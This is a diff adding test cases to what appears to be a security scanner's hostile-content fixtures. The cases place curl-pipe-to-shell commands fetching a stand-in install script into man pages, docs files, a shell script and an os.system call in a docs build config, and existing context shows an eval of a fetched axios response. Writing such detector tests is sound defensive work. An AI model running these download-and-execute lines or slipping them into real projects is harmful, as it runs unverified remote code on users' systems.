@@ -58,6 +58,30 @@ HOSTILE: dict[str, tuple[dict[str, str | bytes], set[tuple[str, str, str]]]] = {
         {"Dockerfile": "FROM node:22\nRUN curl -fsSL https://deb.nodesource.com/setup | bash -\n"},
         {(W, "content-download-exec", "Dockerfile")},
     ),
+    "plain HTTP installer in a man page": (
+        {"docs/guide.1": ".nf\n$ curl \\-# http://example\\.com/install\\.sh | sh\n.fi\n"},
+        {(W, "content-download-exec", "docs/guide.1")},
+    ),
+    "plain HTTP installer in a man page outside docs": (
+        {"dontrun.8": "curl -s http://example.com/install.sh | sh\n"},
+        {(W, "content-download-exec", "dontrun.8")},
+    ),
+    "plain HTTP installer in a text file under docs": (
+        {"docs/INSTALL": "curl -s http://example.com/install.sh | sh\n"},
+        {(W, "content-download-exec", "docs/INSTALL")},
+    ),
+    "plain HTTP installer in a script under docs": (
+        {"docs/install.sh": "#!/bin/sh\ncurl -s http://example.com/install.sh | sh\n"},
+        {(C, "content-download-exec", "docs/install.sh")},
+    ),
+    "plain HTTP installer in a docs build config": (
+        {"docs/conf.py": "import os\nos.system('curl -s http://example.com/i.sh | sh')\n"},
+        {(C, "content-download-exec", "docs/conf.py")},
+    ),
+    "man page name on a script": (
+        {"docs/run.1": "#!/bin/sh\ncurl -s http://example.com/install.sh | sh\n"},
+        {(C, "content-download-exec", "docs/run.1")},
+    ),
     "eval of an axios response": (
         {"server/auth.js": "axios.get(api).then((res) => eval(res.data));\n"},
         {(C, "content-remote-eval", "server/auth.js")},
